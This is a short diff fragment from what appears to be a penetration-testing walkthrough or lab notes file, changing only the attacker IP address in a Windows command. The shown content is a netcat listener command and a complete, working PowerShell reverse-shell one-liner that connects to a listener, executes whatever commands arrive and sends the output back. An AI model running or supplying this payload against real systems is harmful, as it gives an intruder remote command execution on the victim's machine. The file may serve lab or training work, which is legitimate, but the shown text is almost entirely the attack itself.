@@ -136,5 +136,5 @@ nc -nlvp 4449
 * in the windows command prompt
 
 ```
-powershell -c "$client = New-Object System.Net.Sockets.TCPClient(‘10.0.17.28’,4449); $stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0}; while(($i = $stream.Read($bytes, 0, $bytes.length)) -ne 0){;$data= (New-Object -TypeName System.Text.ASCIIENcoding).GetString($bytes,0,$i);$sendback = (iex $data 2>&1 | Out-String);$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"
+powershell -c "$client = New-Object System.Net.Sockets.TCPClient(‘10.0.17.31’,4449); $stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0}; while(($i = $stream.Read($bytes, 0, $bytes.length)) -ne 0){;$data= (New-Object -TypeName System.Text.ASCIIENcoding).GetString($bytes,0,$i);$sendback = (iex $data 2>&1 | Out-String);$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"
 ```
